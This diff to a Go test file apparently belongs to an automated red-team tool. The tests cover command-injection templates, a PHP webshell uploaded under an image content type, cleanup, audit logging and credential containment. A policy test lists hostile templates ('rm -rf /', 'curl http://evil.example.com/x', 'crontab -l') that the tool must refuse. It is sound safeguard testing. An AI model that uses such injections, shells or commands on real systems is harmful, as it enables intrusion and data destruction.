@@ -12,6 +12,7 @@ import (
 	"time"
 
 	"github.com/Autumn-27/artex/db"
+	"github.com/Autumn-27/artex/traffic"
 )
 
 // shellLab is a tiny model of a target: an injectable endpoint, an upload
@@ -24,6 +25,15 @@ type shellLab struct {
 	requests int
 	files    map[string]string
 	reflect  bool
+	// brokenShell makes the uploaded file answer without executing, so the marker
+	// verification fails while the file is still on the target.
+	brokenShell bool
+	// execStatus makes the injectable endpoint answer that status instead of
+	// running anything.
+	execStatus int
+	// headers records every request header set the lab received, for the
+	// cross-origin and credential-leak assertions.
+	headers []http.Header
 }
 
 func newShellLab(t *testing.T) *shellLab {
@@ -37,12 +47,34 @@ func newShellLab(t *testing.T) *shellLab {
 func (s *shellLab) handle(w http.ResponseWriter, r *http.Request) {
 	s.mu.Lock()
 	s.requests++
+	s.headers = append(s.headers, r.Header.Clone())
 	s.mu.Unlock()
 	switch {
 	case r.URL.Path == "/ping":
-		s.inject(w, r, r.URL.Query().Get("host"))
+		if s.execStatus != 0 {
+			w.WriteHeader(s.execStatus)
+			_, _ = io.WriteString(w, "refused by the application")
+			return
+		}
+		s.inject(w, r.URL.Query().Get("host"))
+	case r.URL.Path == "/search":
+		// The same two layers a WAF bypass has to cross: a filter that matches the
+		// plain keyword and an application that shows a database error on an
+		// unbalanced quote.
+		q := r.URL.Query().Get("q")
+		if strings.Contains(q, "UNION SELECT") {
+			w.WriteHeader(403)
+			_, _ = io.WriteString(w, "Request blocked by the web application firewall")
+			return
+		}
+		if strings.Count(q, "'")%2 == 1 {
+			w.WriteHeader(500)
+			_, _ = io.WriteString(w, "SQLSTATE[42000]: Syntax error or access violation")
+			return
+		}
+		_, _ = io.WriteString(w, "ok")
 	case r.URL.Path == "/echo":
-		s.inject(w, r, r.URL.Query().Get("host"))
+		s.inject(w, "you sent: "+r.URL.Query().Get("host"))
 	case r.URL.Path == "/upload":
 		name, content, err := readUpload(r)
 		if err != nil {
@@ -67,11 +99,15 @@ func (s *shellLab) handle(w http.ResponseWriter, r *http.Request) {
 			return
 		}
 		cmd := r.URL.Query().Get("cmd")
-		if cmd == "__artex_cleanup__" {
+		if cmd == redteamCleanupValue {
 			s.mu.Lock()
 			delete(s.files, name)
 			s.mu.Unlock()
 			_, _ = io.WriteString(w, "ARTEX-REMOVED")
+			return
+		}
+		if s.brokenShell {
+			_, _ = io.WriteString(w, "the file is not executable")
 			return
 		}
 		_, _ = io.WriteString(w, runLabCommand(cmd))
@@ -80,7 +116,7 @@ func (s *shellLab) handle(w http.ResponseWriter, r *http.Request) {
 	}
 }
 
-func (s *shellLab) inject(w http.ResponseWriter, r *http.Request, value string) {
+func (s *shellLab) inject(w http.ResponseWriter, value string) {
 	if s.reflect {
 		_, _ = io.WriteString(w, "you sent: "+value)
 		return
@@ -159,6 +195,35 @@ func runLabCommand(cmd string) string {
 	return ""
 }
 
+func (s *shellLab) count() int {
+	s.mu.Lock()
+	defer s.mu.Unlock()
+	return s.requests
+}
+
+func (s *shellLab) hasFile(name string) bool {
+	s.mu.Lock()
+	defer s.mu.Unlock()
+	_, ok := s.files[name]
+	return ok
+}
+
+// sawSecret reports whether any header the lab received carried value.
+func (s *shellLab) sawSecret(value string) bool {
+	s.mu.Lock()
+	defer s.mu.Unlock()
+	for _, h := range s.headers {
+		for _, values := range h {
+			for _, v := range values {
+				if strings.Contains(v, value) {
+					return true
+				}
+			}
+		}
+	}
+	return false
+}
+
 // dbSession builds one session row for the lifecycle tests.
 func dbSession(store *db.ExplorationStore, taskID, kind, state string) db.RedteamSession {
 	now := time.Now()
@@ -174,17 +239,42 @@ func dbSession(store *db.ExplorationStore, taskID, kind, state string) db.Redtea
 	}
 }
 
-func (s *shellLab) count() int {
-	s.mu.Lock()
-	defer s.mu.Unlock()
-	return s.requests
+// countSessionActions counts the audit rows of one action.
+func countSessionActions(t *testing.T, handle *db.DB, sessionID int64, action string) int {
+	t.Helper()
+	n, err := handle.CountRedteamSessionActions(context.Background(), sessionID, action)
+	if err != nil {
+		t.Fatalf("count %s actions: %v", action, err)
+	}
+	return n
 }
 
-func (s *shellLab) hasFile(name string) bool {
-	s.mu.Lock()
-	defer s.mu.Unlock()
-	_, ok := s.files[name]
-	return ok
+// dumpSessionAndActions serialises everything the database holds for one session,
+// so a credential-leak assertion can inspect exactly what was stored.
+func dumpSessionAndActions(t *testing.T, handle *db.DB, sessionID int64) string {
+	t.Helper()
+	sess, err := handle.GetRedteamSession(context.Background(), sessionID)
+	if err != nil {
+		t.Fatalf("read session: %v", err)
+	}
+	b, _ := json.Marshal(sess)
+	var rows []string
+	rs, err := handle.QueryContext(context.Background(),
+		`SELECT COALESCE(command_sha256,''), COALESCE(output_sha256,''), status,
+		        COALESCE(array_to_string(exchange_ids, ','), '')
+		   FROM redteam_session_actions WHERE session_id=$1 ORDER BY id`, sessionID)
+	if err != nil {
+		t.Fatalf("read actions: %v", err)
+	}
+	defer rs.Close()
+	for rs.Next() {
+		var commandHash, outputHash, status, ids string
+		if err := rs.Scan(&commandHash, &outputHash, &status, &ids); err != nil {
+			t.Fatalf("scan action: %v", err)
+		}
+		rows = append(rows, commandHash+"|"+outputHash+"|"+status+"|"+ids)
+	}
+	return string(b) + "\n" + strings.Join(rows, "\n")
 }
 
 // --- cmd_http ---
@@ -209,12 +299,12 @@ func TestGetShellCmdHTTPOpenExecClose(t *testing.T) {
 		t.Fatalf("getshell_open failed: %s", open.Flatten())
 	}
 	var opened struct {
-		SessionID    int64  `json:"session_id"`
-		State        string `json:"state"`
-		Verified     bool   `json:"verified"`
-		Verdict      string `json:"verdict"`
-		FootholdID   int64  `json:"foothold_fact_id"`
-		CapabilityID int64  `json:"capability_fact_id"`
+		SessionID    int64    `json:"session_id"`
+		State        string   `json:"state"`
+		Verified     bool     `json:"verified"`
+		Verdict      string   `json:"verdict"`
+		FootholdID   int64    `json:"foothold_fact_id"`
+		CapabilityID int64    `json:"capability_fact_id"`
 		EvidenceIDs  []string `json:"evidence_ids"`
 	}
 	if err := json.Unmarshal([]byte(open.Flatten()), &opened); err != nil {
@@ -232,6 +322,24 @@ func TestGetShellCmdHTTPOpenExecClose(t *testing.T) {
 	}
 	if caps, _ := store.FactsBySubtype("capability"); len(caps) != 1 {
 		t.Fatalf("capability facts = %d", len(caps))
+	}
+
+	// B1: the evidence ids must survive the text[] round trip.
+	handle := store.DB()
+	sess, err := handle.GetRedteamSession(context.Background(), opened.SessionID)
+	if err != nil {
+		t.Fatalf("read back session: %v", err)
+	}
+	if len(sess.EvidenceIDs) == 0 || len(sess.EvidenceIDs) != len(opened.EvidenceIDs) {
+		t.Fatalf("evidence round trip: stored %v, written %v", sess.EvidenceIDs, opened.EvidenceIDs)
+	}
+	for i, id := range opened.EvidenceIDs {
+		if sess.EvidenceIDs[i] != id {
+			t.Fatalf("evidence order/content changed: %v vs %v", sess.EvidenceIDs, opened.EvidenceIDs)
+		}
+	}
+	if sess.CapabilityNodeID != opened.CapabilityID {
+		t.Fatalf("capability link = %d, want %d", sess.CapabilityNodeID, opened.CapabilityID)
 	}
 
 	exec := callTool(t, tsx.getshellExecTool(), ctx, map[string]any{
@@ -270,16 +378,77 @@ func TestGetShellCmdHTTPOpenExecClose(t *testing.T) {
 		t.Fatalf("getshell_close failed: %s", closing.Flatten())
 	}
 	var closed struct {
-		State string `json:"state"`
+		State   string `json:"state"`
+		Cleaned bool   `json:"cleaned"`
 	}
 	if err := json.Unmarshal([]byte(closing.Flatten()), &closed); err != nil {
 		t.Fatalf("close output: %v %q", err, closing.Flatten())
 	}
-	if closed.State != "closed" {
-		t.Fatalf("close state = %q", closed.State)
+	if closed.State != "closed" || !closed.Cleaned {
+		t.Fatalf("close = %+v", closed)
 	}
 	if sessions, _ := store.RedteamSessions(context.Background(), []string{"active"}, 10); len(sessions) != 0 {
 		t.Fatalf("an active session survived close: %d", len(sessions))
+	}
+	// B5.5: the close is audited.
+	if n := countSessionActions(t, handle, opened.SessionID, db.RedteamActionClose); n != 1 {
+		t.Fatalf("close audit rows = %d, want 1", n)
+	}
+	// B5.6: closing twice reports the recorded outcome, not a fresh claim.
+	again := callTool(t, tsx.getshellCloseTool(), ctx, map[string]any{"session_id": opened.SessionID})
+	if again.IsError {
+		t.Fatalf("second close failed: %s", again.Flatten())
+	}
+	var reopened struct {
+		State   string `json:"state"`
+		Cleaned bool   `json:"cleaned"`
+		Note    string `json:"note"`
+	}
+	if err := json.Unmarshal([]byte(again.Flatten()), &reopened); err != nil {
+		t.Fatalf("second close output: %v %q", err, again.Flatten())
+	}
+	if reopened.State != "closed" || reopened.Note == "" {
+		t.Fatalf("second close = %+v", reopened)
+	}
+}
+
+// B6: the marker hash binds the nonces the target computed over, so two opens are
+// never the same value.
+func TestGetShellMarkerHashBindsTheNonces(t *testing.T) {
+	lab := newShellLab(t)
+	store := guardTaskStore(t)
+	rec := newRedteamMemoryRecorder()
+	rec.seed("seed", "GET", lab.URL+"/ping?host=127.0.0.1", nil, nil, 200, nil, "no injection here")
+	tsx := NewToolSet(store, "worker")
+	handle := store.DB()
+
+	open := func() db.RedteamSession {
+		res := callTool(t, tsx.getshellOpenTool(), redteamCtx(rec, true), map[string]any{
+			"kind": "cmd_http", "seed_exchange_id": "seed", "param": "host", "in": "query",
+			"template": "127.0.0.1; {{CMD}}",
+		})
+		if res.IsError {
+			t.Fatalf("open failed: %s", res.Flatten())
+		}
+		var out struct {
+			SessionID int64 `json:"session_id"`
+		}
+		if err := json.Unmarshal([]byte(res.Flatten()), &out); err != nil {
+			t.Fatalf("open output: %v", err)
+		}
+		sess, err := handle.GetRedteamSession(context.Background(), out.SessionID)
+		if err != nil {
+			t.Fatalf("read session: %v", err)
+		}
+		return *sess
+	}
+	first, second := open(), open()
+	if first.MarkerHash == "" || first.MarkerHash == second.MarkerHash {
+		t.Fatalf("marker hashes are equal or empty: %q %q", first.MarkerHash, second.MarkerHash)
+	}
+	constant := redteamHashHex([]byte(MarkerExpectedToken("marker")))
+	if first.MarkerHash == constant {
+		t.Fatal("marker hash is the constant hash of a fixed token")
 	}
 }
 
@@ -332,7 +501,163 @@ func TestGetShellRefusesWhenTheSwitchIsOff(t *testing.T) {
 	}
 }
 
+// B4: the fixed part of the template is a command too and must pass the policy.
+func TestGetShellTemplateCommandPolicy(t *testing.T) {
+	lab := newShellLab(t)
+	store := guardTaskStore(t)
+	rec := newRedteamMemoryRecorder()
+	rec.seed("seed", "GET", lab.URL+"/ping?host=127.0.0.1", nil, nil, 200, nil, "x")
+	tsx := NewToolSet(store, "worker")
+
+	for _, tc := range []struct{ name, template string }{
+		{"destructive suffix", "id; rm -rf / # {{CMD}}"},
+		{"destructive prefix", "rm -rf /; {{CMD}}"},
+		{"outbound prefix", "curl http://evil.example.com/x; {{CMD}}"},
+		{"persistence prefix", "crontab -l; {{CMD}}"},
+		{"two placeholders", "{{CMD}} {{CMD}}"},
+		{"too long", "127.0.0.1; {{CMD}}" + strings.Repeat(" ", redteamTemplateMaxBytes)},
+	} {
+		before := lab.count()
+		res := callTool(t, tsx.getshellOpenTool(), redteamCtx(rec, true), map[string]any{
+			"kind": "cmd_http", "seed_exchange_id": "seed", "param": "host", "in": "query",
+			"template": tc.template,
+		})
+		if !res.IsError || !strings.Contains(res.Flatten(), "refused by policy") {
+			t.Fatalf("%s: %v %q", tc.name, res.IsError, res.Flatten())
+		}
+		if lab.count() != before {
+			t.Fatalf("%s: %d requests were sent", tc.name, lab.count()-before)
+		}
+	}
+	if sessions, _ := store.RedteamSessions(context.Background(), nil, 10); len(sessions) != 0 {
+		t.Fatalf("a refused template opened %d sessions", len(sessions))
+	}
+}
+
+// B7: a policy refusal inside exec sent nothing, so the session is still healthy.
+func TestGetShellExecRefusalKeepsTheSessionHealthy(t *testing.T) {
+	store := guardTaskStore(t)
+	handle := store.DB()
+	// A session whose URL is outside the run's scope: the send is refused before it
+	// leaves, which must not mark the session stale.
+	sess := dbSession(store, "9001", db.RedteamKindCmdHTTP, db.RedteamStateActive)
+	sess.URL = "http://10.99.99.99:8080/x?host=127.0.0.1"
+	sess.Host = "10.99.99.99"
+	if _, err := handle.CreateRedteamSession(context.Background(), sess); err != nil {
+		t.Fatalf("create session: %v", err)
+	}
+	rec := newRedteamMemoryRecorder()
+	rec.seed("seed", "GET", sess.URL, nil, nil, 200, nil, "x")
+	handle.AppendRedteamSessionEvidence(context.Background(), sess.ID, nil)
+
+	res := callTool(t, NewToolSet(store, "worker").getshellExecTool(), redteamCtx(rec, true), map[string]any{
+		"session_id": sess.ID, "command": "id",
+	})
+	if !res.IsError || !strings.Contains(res.Flatten(), "not_sent") {
+		t.Fatalf("out-of-scope exec: %v %q", res.IsError, res.Flatten())
+	}
+	after, err := handle.GetRedteamSession(context.Background(), sess.ID)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if after.State != db.RedteamStateActive {
+		t.Fatalf("a refusal that sent nothing marked the session %q", after.State)
+	}
+	if n := countSessionActions(t, handle, sess.ID, db.RedteamActionExec); n != 1 {
+		t.Fatalf("refusal audit rows = %d, want 1", n)
+	}
+}
+
+// B7: an application error status is not command output.
+func TestGetShellExecHTTPErrorIsNotOutput(t *testing.T) {
+	lab := newShellLab(t)
+	lab.execStatus = 403
+	store := guardTaskStore(t)
+	rec := newRedteamMemoryRecorder()
+	seedURL := lab.URL + "/ping?host=127.0.0.1"
+	rec.seed("seed", "GET", seedURL, nil, nil, 200, nil, "x")
+	res := callTool(t, NewToolSet(store, "worker").getshellOpenTool(), redteamCtx(rec, true), map[string]any{
+		"kind": "cmd_http", "seed_exchange_id": "seed", "param": "host", "in": "query",
+		"template": "127.0.0.1; {{CMD}}",
+	})
+	// The marker cannot pass against a 403 endpoint, so no session opens; the point
+	// of the test is that an exec against an error status is never "ok".
+	if !res.IsError {
+		t.Fatalf("open should fail against a refusing endpoint: %s", res.Flatten())
+	}
+	if sessions, _ := store.RedteamSessions(context.Background(), nil, 10); len(sessions) != 0 {
+		t.Fatalf("%d sessions opened against a refusing endpoint", len(sessions))
+	}
+
+	// Now a healthy open followed by an endpoint that starts failing.
+	lab.execStatus = 0
+	rec2 := newRedteamMemoryRecorder()
+	rec2.seed("seed", "GET", seedURL, nil, nil, 200, nil, "x")
+	tsx := NewToolSet(store, "worker")
+	ctx := redteamCtx(rec2, true)
+	opened := callTool(t, tsx.getshellOpenTool(), ctx, map[string]any{
+		"kind": "cmd_http", "seed_exchange_id": "seed", "param": "host", "in": "query",
+		"template": "127.0.0.1; {{CMD}}",
+	})
+	if opened.IsError {
+		t.Fatalf("open failed: %s", opened.Flatten())
+	}
+	var out struct {
+		SessionID int64 `json:"session_id"`
+	}
+	if err := json.Unmarshal([]byte(opened.Flatten()), &out); err != nil {
+		t.Fatal(err)
+	}
+	lab.execStatus = 500
+	exec := callTool(t, tsx.getshellExecTool(), ctx, map[string]any{"session_id": out.SessionID, "command": "id"})
+	if !exec.IsError {
+		t.Fatalf("a 500 answer must not be a successful exec: %s", exec.Flatten())
+	}
+	var ran struct {
+		Status     string `json:"status"`
+		Output     string `json:"output"`
+		HTTPStatus int    `json:"http_status"`
+	}
+	if err := json.Unmarshal([]byte(exec.Flatten()), &ran); err != nil {
+		t.Fatalf("exec output: %v %q", err, exec.Flatten())
+	}
+	if ran.Status != "http_error" || ran.Output != "" || ran.HTTPStatus != 500 {
+		t.Fatalf("exec = %+v", ran)
+	}
+}
+
 // --- webshell_http ---
+
+func webshellOpen(t *testing.T, tsx *ToolSet, ctx context.Context, lab *shellLab, filename string) actoolResultView {
+	t.Helper()
+	res := callTool(t, tsx.getshellOpenTool(), ctx, map[string]any{
+		"kind":             "webshell_http",
+		"seed_exchange_id": "seed",
+		"upload": map[string]any{
+			"url": lab.URL + "/upload", "method": "POST", "file_field": "file",
+			"filename": filename, "content_type": "image/jpeg", "lang": "php",
+		},
+		"shell_url":   lab.URL + "/uploads/" + filename,
+		"shell_param": "cmd",
+	})
+	var view actoolResultView
+	if err := json.Unmarshal([]byte(res.Flatten()), &view); err != nil {
+		t.Fatalf("open output: %v %q", err, res.Flatten())
+	}
+	view.isError = res.IsError
+	return view
+}
+
+type actoolResultView struct {
+	SessionID int64  `json:"session_id"`
+	Verified  bool   `json:"verified"`
+	Verdict   string `json:"verdict"`
+	State     string `json:"state"`
+	Removed   bool   `json:"removed"`
+	Residue   string `json:"residue"`
+	Note      string `json:"note"`
+	isError   bool
+}
 
 func TestGetShellWebshellUploadExecAndCleanup(t *testing.T) {
 	lab := newShellLab(t)
@@ -342,28 +667,8 @@ func TestGetShellWebshellUploadExecAndCleanup(t *testing.T) {
 
 	tsx := NewToolSet(store, "worker")
 	ctx := redteamCtx(rec, true)
-	open := callTool(t, tsx.getshellOpenTool(), ctx, map[string]any{
-		"kind":             "webshell_http",
-		"seed_exchange_id": "seed",
-		"upload": map[string]any{
-			"url": lab.URL + "/upload", "method": "POST", "file_field": "file",
-			"filename": "avatar.php", "content_type": "image/jpeg", "lang": "php",
-		},
-		"shell_url":   lab.URL + "/uploads/avatar.php",
-		"shell_param": "cmd",
-	})
-	if open.IsError {
-		t.Fatalf("webshell open failed: %s", open.Flatten())
-	}
-	var opened struct {
-		SessionID int64  `json:"session_id"`
-		Verified  bool   `json:"verified"`
-		Verdict   string `json:"verdict"`
-	}
-	if err := json.Unmarshal([]byte(open.Flatten()), &opened); err != nil {
-		t.Fatalf("open output: %v %q", err, open.Flatten())
-	}
-	if !opened.Verified || opened.SessionID == 0 || opened.Verdict != MarkerConfirmed {
+	opened := webshellOpen(t, tsx, ctx, lab, "avatar.php")
+	if opened.isError || !opened.Verified || opened.SessionID == 0 || opened.Verdict != MarkerConfirmed {
 		t.Fatalf("open = %+v", opened)
 	}
 	if !lab.hasFile("avatar.php") {
@@ -384,41 +689,248 @@ func TestGetShellWebshellUploadExecAndCleanup(t *testing.T) {
 	if lab.hasFile("avatar.php") {
 		t.Fatal("the uploaded shell was not removed")
 	}
+	if n := countSessionActions(t, store.DB(), opened.SessionID, db.RedteamActionCleanup); n != 1 {
+		t.Fatalf("cleanup audit rows = %d, want 1", n)
+	}
 }
 
-// Task lifecycle: a cmd_http session is closed, a file artifact is reported as a
-// residue instead of being claimed as cleaned.
-func TestRedteamTaskCleanupSettlesSessions(t *testing.T) {
+// B5.1: an upload that does not execute must still be removed again.
+func TestGetShellUploadVerificationFailureRemovesTheFile(t *testing.T) {
+	lab := newShellLab(t)
+	lab.brokenShell = true
 	store := guardTaskStore(t)
-	handle := store.DB()
-	if handle == nil {
-		t.Fatal("no database handle")
+	rec := newRedteamMemoryRecorder()
+	rec.seed("seed", "POST", lab.URL+"/upload", nil, nil, 200, nil, "uploaded")
+
+	opened := webshellOpen(t, NewToolSet(store, "worker"), redteamCtx(rec, true), lab, "avatar.php")
+	if !opened.isError {
+		t.Fatalf("a non-executable upload must not open a session: %+v", opened)
 	}
-	taskID := "9001"
-	base := dbSession(store, taskID, "cmd_http", "active")
-	if _, err := handle.CreateRedteamSession(context.Background(), base); err != nil {
-		t.Fatalf("create cmd_http session: %v", err)
+	if !opened.Removed {
+		t.Fatalf("the uploaded file was not removed: %+v", opened)
 	}
-	file := dbSession(store, taskID, "webshell_http", "active")
-	if _, err := handle.CreateRedteamSession(context.Background(), file); err != nil {
-		t.Fatalf("create webshell session: %v", err)
+	if lab.hasFile("avatar.php") {
+		t.Fatal("the uploaded file is still on the target")
 	}
-	closed, failed, note := RedteamTaskCleanup(context.Background(), handle, taskID, 5*time.Second)
-	if closed != 1 || failed != 1 {
-		t.Fatalf("cleanup = closed %d failed %d (%s)", closed, failed, note)
+	if sessions, _ := store.RedteamSessions(context.Background(), nil, 10); len(sessions) != 0 {
+		t.Fatalf("%d sessions opened for a non-executable upload", len(sessions))
 	}
-	if !strings.Contains(note, "manual removal") {
-		t.Fatalf("residue note = %q", note)
+}
+
+// B3: session credentials never leave the seed exchange's origin.
+func TestGetShellWebshellRefusesAnotherOrigin(t *testing.T) {
+	labA := newShellLab(t)
+	labB := newShellLab(t)
+	store := guardTaskStore(t)
+	rec := newRedteamMemoryRecorder()
+	rec.seed("seed", "POST", labA.URL+"/upload",
+		[]traffic.HARHeader{{Name: "Cookie", Value: "session=SECRET"}}, nil, 200, nil, "uploaded")
+
+	res := callTool(t, NewToolSet(store, "worker").getshellOpenTool(), redteamCtx(rec, true), map[string]any{
+		"kind": "webshell_http", "seed_exchange_id": "seed",
+		"upload": map[string]any{
+			"url": labB.URL + "/upload", "method": "POST", "file_field": "file",
+			"filename": "avatar.php", "content_type": "image/jpeg", "lang": "php",
+		},
+		"shell_url":   labB.URL + "/uploads/avatar.php",
+		"shell_param": "cmd",
+	})
+	if !res.IsError || !strings.Contains(res.Flatten(), "same origin") {
+		t.Fatalf("cross-origin open: %v %q", res.IsError, res.Flatten())
 	}
-	sessions, err := handle.RedteamSessionsByTask(context.Background(), taskID, nil, 10)
+	if labB.count() != 0 {
+		t.Fatalf("the second origin received %d requests", labB.count())
+	}
+	if labB.sawSecret("SECRET") {
+		t.Fatal("the seed credential was sent to another origin")
+	}
+
+	// The same shape on one origin is accepted, and the credential stays inside.
+	ok := webshellOpen(t, NewToolSet(store, "worker"), redteamCtx(rec, true), labA, "avatar.php")
+	if ok.isError || !ok.Verified {
+		t.Fatalf("same-origin open failed: %+v", ok)
+	}
+	if labB.sawSecret("SECRET") {
+		t.Fatal("the seed credential leaked to the other origin")
+	}
+}
+
+// B5.4: leaving an uploaded shell behind is not a cleanup.
+func TestGetShellCloseRefusesDisabledCleanupForWebshell(t *testing.T) {
+	lab := newShellLab(t)
+	store := guardTaskStore(t)
+	rec := newRedteamMemoryRecorder()
+	rec.seed("seed", "POST", lab.URL+"/upload", nil, nil, 200, nil, "uploaded")
+	tsx := NewToolSet(store, "worker")
+	ctx := redteamCtx(rec, true)
+	opened := webshellOpen(t, tsx, ctx, lab, "avatar.php")
+	if opened.isError || !opened.Verified {
+		t.Fatalf("open failed: %+v", opened)
+	}
+	res := callTool(t, tsx.getshellCloseTool(), ctx, map[string]any{
+		"session_id": opened.SessionID, "cleanup": false,
+	})
+	if !res.IsError || !strings.Contains(res.Flatten(), "cleanup=false is refused") {
+		t.Fatalf("cleanup=false: %v %q", res.IsError, res.Flatten())
+	}
+	if !lab.hasFile("avatar.php") {
+		t.Fatal("the file was removed although the close was refused")
+	}
+	after, err := store.DB().GetRedteamSession(context.Background(), opened.SessionID)
 	if err != nil {
 		t.Fatal(err)
 	}
-	states := map[string]int{}
-	for _, s := range sessions {
-		states[s.State+"|"+s.Kind]++
+	if after.State != db.RedteamStateActive {
+		t.Fatalf("a refused close changed the state to %q", after.State)
 	}
-	if states["closed|cmd_http"] != 1 || states["cleanup_failed|webshell_http"] != 1 {
+}
+
+// AC-GS-11: the session and audit rows hold no credential and no command text.
+func TestGetShellRowsHoldNoCredentials(t *testing.T) {
+	lab := newShellLab(t)
+	store := guardTaskStore(t)
+	handle := store.DB()
+	secretCookie, secretToken := "SESSIONCOOKIESECRET", "BEARERTOKENSECRET"
+	rec := newRedteamMemoryRecorder()
+	rec.seed("seed", "GET", lab.URL+"/ping?host=127.0.0.1",
+		[]traffic.HARHeader{
+			{Name: "Cookie", Value: "session=" + secretCookie},
+			{Name: "Authorization", Value: "Bearer " + secretToken},
+		}, nil, 200, nil, "no injection here")
+
+	tsx := NewToolSet(store, "worker")
+	ctx := redteamCtx(rec, true)
+	opened := callTool(t, tsx.getshellOpenTool(), ctx, map[string]any{
+		"kind": "cmd_http", "seed_exchange_id": "seed", "param": "host", "in": "query",
+		"template": "127.0.0.1; {{CMD}}",
+	})
+	if opened.IsError {
+		t.Fatalf("open failed: %s", opened.Flatten())
+	}
+	var out struct {
+		SessionID int64 `json:"session_id"`
+	}
+	if err := json.Unmarshal([]byte(opened.Flatten()), &out); err != nil {
+		t.Fatal(err)
+	}
+	if !lab.sawSecret(secretCookie) {
+		t.Fatal("the recorded Cookie was not reused on the request")
+	}
+	dump := dumpSessionAndActions(t, handle, out.SessionID)
+	for _, secret := range []string{secretCookie, secretToken, "id -u"} {
+		if strings.Contains(dump, secret) {
+			t.Fatalf("the database rows contain %q: %s", secret, dump)
+		}
+	}
+	// The audit rows keep digests, and the evidence ids still resolve.
+	if n := countSessionActions(t, handle, out.SessionID, db.RedteamActionOpen); n != 1 {
+		t.Fatalf("open audit rows = %d", n)
+	}
+}
+
+// --- task lifecycle ---
+
+func TestRedteamSettleTaskSettlesEverySession(t *testing.T) {
+	lab := newShellLab(t)
+	store := guardTaskStore(t)
+	handle := store.DB()
+	rec := newRedteamMemoryRecorder()
+	rec.seed("seed", "POST", lab.URL+"/upload", nil, nil, 200, nil, "uploaded")
+
+	// A cmd_http session has no artifact and must end closed.
+	cmd := dbSession(store, "9001", db.RedteamKindCmdHTTP, db.RedteamStateActive)
+	cmdID, err := handle.CreateRedteamSession(context.Background(), cmd)
+	if err != nil {
+		t.Fatalf("create cmd_http session: %v", err)
+	}
+	// A webshell session whose authentication exchange is unknown cannot be
+	// cleaned: it must be recorded as a residue, never as cleaned.
+	file := dbSession(store, "9001", db.RedteamKindWebshellHTTP, db.RedteamStateActive)
+	file.AuthExchangeID = ""
+	fileID, err := handle.CreateRedteamSession(context.Background(), file)
+	if err != nil {
+		t.Fatalf("create webshell session: %v", err)
+	}
+
+	closed, failed, note := RedteamSettleTask(redteamCtx(rec, true), handle, rec, "9001", 5*time.Second)
+	if closed != 1 || failed != 1 {
+		t.Fatalf("settle = closed %d failed %d (%s)", closed, failed, note)
+	}
+	if !strings.Contains(note, "getshell residue") {
+		t.Fatalf("residue note = %q", note)
+	}
+	states := map[int64]string{}
+	for _, id := range []int64{cmdID, fileID} {
+		sess, err := handle.GetRedteamSession(context.Background(), id)
+		if err != nil {
+			t.Fatal(err)
+		}
+		states[id] = sess.State
+	}
+	if states[cmdID] != db.RedteamStateClosed || states[fileID] != db.RedteamStateCleanupFailed {
 		t.Fatalf("states = %v", states)
+	}
+	if n := countSessionActions(t, handle, cmdID, db.RedteamActionClose); n != 1 {
+		t.Fatalf("task settlement wrote %d close rows, want 1", n)
+	}
+	// B5.5: the closing foothold fact exists for a settled session.
+	if facts, _ := store.FactsBySubtype("foothold"); len(facts) == 0 {
+		t.Fatal("no closing foothold fact was written")
+	}
+}
+
+// B5.2: with the task scope and evidence store available, the uploaded file is
+// really removed.
+func TestRedteamSettleTaskRemovesTheShell(t *testing.T) {
+	lab := newShellLab(t)
+	store := guardTaskStore(t)
+	handle := store.DB()
+	rec := newRedteamMemoryRecorder()
+	rec.seed("seed", "POST", lab.URL+"/upload", nil, nil, 200, nil, "uploaded")
+
+	tsx := NewToolSet(store, "worker")
+	ctx := redteamCtx(rec, true)
+	opened := webshellOpen(t, tsx, ctx, lab, "avatar.php")
+	if opened.isError || !opened.Verified {
+		t.Fatalf("open failed: %+v", opened)
+	}
+	if !lab.hasFile("avatar.php") {
+		t.Fatal("the upload did not land")
+	}
+	closed, failed, note := RedteamSettleTask(ctx, handle, rec, "9001", 5*time.Second)
+	if closed != 1 || failed != 0 {
+		t.Fatalf("settle = closed %d failed %d (%s)", closed, failed, note)
+	}
+	if lab.hasFile("avatar.php") {
+		t.Fatal("the task settlement left the shell on the target")
+	}
+}
+
+// B5.3: settlement does not depend on the exploitation switch. Once the switch is
+// off the tools are gone, so this is the only path that can still settle a
+// session — and it must run anyway.
+func TestRedteamSettleTaskIgnoresTheSwitch(t *testing.T) {
+	lab := newShellLab(t)
+	store := guardTaskStore(t)
+	handle := store.DB()
+	rec := newRedteamMemoryRecorder()
+	rec.seed("seed", "POST", lab.URL+"/upload", nil, nil, 200, nil, "uploaded")
+
+	tsx := NewToolSet(store, "worker")
+	opened := webshellOpen(t, tsx, redteamCtx(rec, true), lab, "avatar.php")
+	if opened.isError || !opened.Verified {
+		t.Fatalf("open failed: %+v", opened)
+	}
+	// The switch is off now: the runtime reports disabled and no tool is exposed.
+	offCtx := redteamCtx(rec, false)
+	if RedteamEnabledFrom(offCtx) {
+		t.Fatal("the test context is not off")
+	}
+	closed, failed, note := RedteamSettleTask(offCtx, handle, rec, "9001", 5*time.Second)
+	if closed != 1 || failed != 0 {
+		t.Fatalf("settle with the switch off = closed %d failed %d (%s)", closed, failed, note)
+	}
+	if lab.hasFile("avatar.php") {
+		t.Fatal("the switch-off settlement left the shell on the target")
 	}
 }
